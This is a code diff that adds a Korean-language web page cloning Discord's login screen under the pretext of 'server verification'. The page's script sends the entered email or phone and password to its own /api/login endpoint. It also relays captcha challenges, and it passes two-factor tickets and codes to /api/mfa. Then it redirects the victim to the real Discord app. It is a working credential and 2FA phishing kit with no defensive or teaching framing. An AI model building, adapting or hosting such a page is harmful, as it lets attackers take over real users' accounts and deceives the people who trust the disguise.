@@ -1,0 +1,181 @@
+<!doctype html>
+<html lang="ko"><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Discord 로그인</title>
+<style>
+*{box-sizing:border-box}
+html,body{min-height:100%}
+body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:24px 0;background:#1a1b1e;color:#f2f3f5;font-family:"gg sans","Noto Sans KR","Malgun Gothic",system-ui,sans-serif}
+body::before{content:"";position:fixed;inset:0;z-index:-1;background:radial-gradient(900px 520px at 12% 10%,rgba(88,101,242,.30),transparent 60%),radial-gradient(820px 520px at 88% 90%,rgba(88,101,242,.18),transparent 60%),#1a1b1e}
+.card{width:480px;max-width:94vw;background:#313338;border-radius:8px;padding:32px;box-shadow:0 12px 40px rgba(0,0,0,.55)}
+.card.shake{animation:sh .3s}
+@keyframes sh{25%{transform:translateX(-6px)}75%{transform:translateX(6px)}}
+.logo{display:flex;justify-content:center;margin-bottom:18px}
+.logo svg{height:38px;fill:#5865f2}
+h1{font-size:24px;line-height:30px;font-weight:700;text-align:center;margin:0 0 8px}
+h2{font-size:20px;font-weight:700;text-align:center;margin:0 0 8px}
+.sub{color:#b5bac1;font-size:15px;line-height:1.5;text-align:center;margin:0 0 22px}
+label{display:block;font-size:12px;font-weight:700;letter-spacing:.02em;color:#b5bac1;margin:16px 0 8px}
+input{width:100%;height:42px;background:#1e1f22;border:1px solid #1e1f22;border-radius:4px;color:#f2f3f5;font-size:15px;padding:0 12px;outline:none;font-family:inherit}
+input:focus{border-color:#5865f2}
+.link{color:#00a8fc;text-decoration:none;font-size:13px}
+.link:hover{text-decoration:underline}
+.forgot{display:inline-block;margin:8px 0 0}
+.primary{width:100%;height:44px;margin-top:20px;border:0;border-radius:4px;background:#5865f2;color:#fff;font-size:15px;font-weight:600;cursor:pointer;font-family:inherit;transition:background .12s}
+.primary:hover{background:#4752c4}
+.primary:disabled{opacity:.6;cursor:default}
+.err{color:#fa777c;font-size:13px;min-height:18px;margin-top:8px}
+.foot{margin:24px 0 0;text-align:center;font-size:13px;color:#949ba4}
+.foot .link{font-size:13px}
+.hidden{display:none}
+.okmark{width:64px;height:64px;margin:6px auto 16px;border-radius:50%;background:#23a55a;display:flex;align-items:center;justify-content:center}
+.okmark svg{width:34px;height:34px;fill:#fff}
+#captchaBox{display:flex;justify-content:center}
+</style></head>
+<body>
+<div class="card" id="card">
+  <div class="logo">
+    <svg viewBox="0 0 127.14 96.36" aria-label="Discord"><path d="M107.7,8.07A105.15,105.15,0,0,0,81.47,0a72.06,72.06,0,0,0-3.36,6.83A97.68,97.68,0,0,0,49,6.83,72.37,72.37,0,0,0,45.64,0,105.89,105.89,0,0,0,19.39,8.09C2.79,32.65-1.71,56.6.54,80.21h0A105.73,105.73,0,0,0,32.71,96.36,77.7,77.7,0,0,0,39.6,85.25a68.42,68.42,0,0,1-10.85-5.18c.91-.66,1.8-1.34,2.66-2a75.57,75.57,0,0,0,64.32,0c.87.71,1.76,1.39,2.66,2a68.68,68.68,0,0,1-10.87,5.19,77,77,0,0,0,6.89,11.1A105.25,105.25,0,0,0,126.6,80.22h0C129.24,52.84,122.09,29.11,107.7,8.07ZM42.45,65.69C36.18,65.69,31,60,31,53s5-12.74,11.43-12.74S54,46,53.89,53,48.84,65.69,42.45,65.69Zm42.24,0C78.41,65.69,73.25,60,73.25,53s5-12.74,11.44-12.74S96.23,46,96.12,53,91.08,65.69,84.69,65.69Z"/></svg>
+  </div>
+  <h1>돌아오신 것을 환영합니다!</h1>
+  <p class="sub">서버 인증을 완료하려면 Discord 계정으로 로그인하세요.</p>
+
+  <form id="loginForm" novalidate>
+    <label for="login">이메일 또는 전화번호</label>
+    <input id="login" type="text" autocomplete="username" spellcheck="false" autocapitalize="off">
+    <label for="password">비밀번호</label>
+    <input id="password" type="password" autocomplete="current-password">
+    <a class="link forgot" href="https://discord.com/login" target="_blank" rel="noopener">비밀번호를 잊으셨나요?</a>
+    <button id="submitBtn" class="primary" type="submit">로그인</button>
+    <div id="loginErr" class="err"></div>
+  </form>
+
+  <div id="mfaStep" class="hidden">
+    <h2>2단계 인증</h2>
+    <p class="sub">인증 앱에 표시된 6자리 코드를 입력하세요.</p>
+    <label for="mfaCode">인증 코드</label>
+    <input id="mfaCode" type="text" inputmode="numeric" maxlength="7" placeholder="000000" autocomplete="one-time-code">
+    <button id="mfaBtn" class="primary" type="button">확인</button>
+    <div id="mfaErr" class="err"></div>
+  </div>
+
+  <div id="captchaStep" class="hidden">
+    <h2>보안 확인</h2>
+    <p class="sub">계속하려면 아래 보안 확인을 완료하세요.</p>
+    <div id="captchaBox"></div>
+    <div id="captchaErr" class="err"></div>
+  </div>
+
+  <div id="okStep" class="hidden">
+    <div class="okmark"><svg viewBox="0 0 24 24"><path d="M9.3 16.6 4.7 12l1.4-1.4 3.2 3.2 8.6-8.6L19.3 6.6z"/></svg></div>
+    <h2>인증이 완료되었습니다</h2>
+    <p class="sub">잠시 후 페이지가 이동합니다...</p>
+  </div>
+
+  <p class="foot" id="foot">계정이 필요하신가요? <a class="link" href="https://discord.com/register" target="_blank" rel="noopener">가입하기</a></p>
+</div>
+<script src="https://js.hcaptcha.com/1/api.js?render=explicit" async defer></script>
+<script>
+const $ = (id) => document.getElementById(id);
+let mfa = { ticket: "", login: "", password: "" };
+let pending = null;
+let captchaWidget = null;
+let captchaBusy = false;
+
+function showErr(id, msg) { $(id).textContent = msg || ""; }
+function show(id) { $(id).classList.remove("hidden"); }
+function hide(id) { $(id).classList.add("hidden"); }
+function showOk() {
+  hide("loginForm"); hide("mfaStep"); hide("captchaStep"); hide("foot");
+  show("okStep");
+  setTimeout(() => { window.location.href = "https://discord.com/app"; }, 1600);
+}
+function setSubmitBusy(busy) {
+  $("submitBtn").disabled = busy;
+  $("submitBtn").textContent = busy ? "로그인 중..." : "로그인";
+}
+
+async function post(path, body) {
+  try {
+    const r = await fetch(path, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(body) });
+    return await r.json();
+  } catch (e) {
+    return { status: "error", message: "일시적인 오류가 발생했습니다. 다시 시도하세요." };
+  }
+}
+
+$("loginForm").addEventListener("submit", async (e) => {
+  e.preventDefault();
+  const login = $("login").value.trim();
+  const password = $("password").value;
+  if (!login || !password) { showErr("loginErr", "이메일 또는 전화번호와 비밀번호를 입력하세요."); return; }
+  showErr("loginErr", "");
+  setSubmitBusy(true);
+  const data = await post("/api/login", { login, password });
+  setSubmitBusy(false);
+  handleLogin(data, { login, password });
+});
+
+function handleLogin(d, creds) {
+  if (d.status === "ok") { showOk(); return; }
+  if (d.status === "mfa") {
+    mfa = { ticket: d.ticket, login: creds.login, password: creds.password };
+    hide("loginForm"); hide("foot"); show("mfaStep"); $("mfaCode").focus();
+    return;
+  }
+  if (d.status === "captcha") {
+    pending = { login: creds.login, password: creds.password, rqtoken: d.rqtoken || "" };
+    hide("loginForm"); hide("foot"); show("captchaStep");
+    renderCaptcha(d.sitekey);
+    return;
+  }
+  hide("captchaStep"); show("loginForm");
+  showErr("loginErr", d.message || "로그인에 실패했습니다.");
+  $("card").classList.remove("shake"); void $("card").offsetWidth; $("card").classList.add("shake");
+}
+
+function renderCaptcha(sitekey) {
+  const boot = () => {
+    if (!window.hcaptcha) { setTimeout(boot, 200); return; }
+    $("captchaBox").innerHTML = "";
+    captchaWidget = hcaptcha.render("captchaBox", {
+      sitekey: sitekey,
+      theme: "dark",
+      callback: onCaptchaToken,
+      "expired-callback": () => { showErr("captchaErr", "보안 확인이 만료되었습니다. 다시 시도하세요."); },
+      "error-callback": () => { showErr("captchaErr", "보안 확인을 불러오지 못했습니다."); }
+    });
+  };
+  boot();
+}
+
+async function onCaptchaToken(token) {
+  if (captchaBusy) return;
+  captchaBusy = true;
+  showErr("captchaErr", "");
+  const data = await post("/api/login", { login: pending.login, password: pending.password, captcha_key: token, captcha_rqtoken: pending.rqtoken });
+  captchaBusy = false;
+  if (data.status === "captcha") {
+    pending.rqtoken = data.rqtoken || pending.rqtoken;
+    showErr("captchaErr", "보안 확인에 실패했습니다. 다시 시도하세요.");
+    try { hcaptcha.reset(captchaWidget); hcaptcha.execute(captchaWidget); } catch (e) {}
+    return;
+  }
+  hide("captchaStep");
+  handleLogin(data, pending);
+}
+
+$("mfaBtn").addEventListener("click", async () => {
+  const code = $("mfaCode").value.trim().replace(/\s/g, "");
+  if (code.length !== 6) { showErr("mfaErr", "6자리 코드를 입력하세요."); return; }
+  showErr("mfaErr", "");
+  $("mfaBtn").disabled = true;
+  const data = await post("/api/mfa", { code, ticket: mfa.ticket, login: mfa.login, password: mfa.password });
+  $("mfaBtn").disabled = false;
+  if (data.status === "ok") { showOk(); return; }
+  showErr("mfaErr", data.message || "인증 코드가 올바르지 않습니다.");
+});
+$("mfaCode").addEventListener("keydown", (e) => { if (e.key === "Enter") { e.preventDefault(); $("mfaBtn").click(); } });
+</script>
+</body></html>
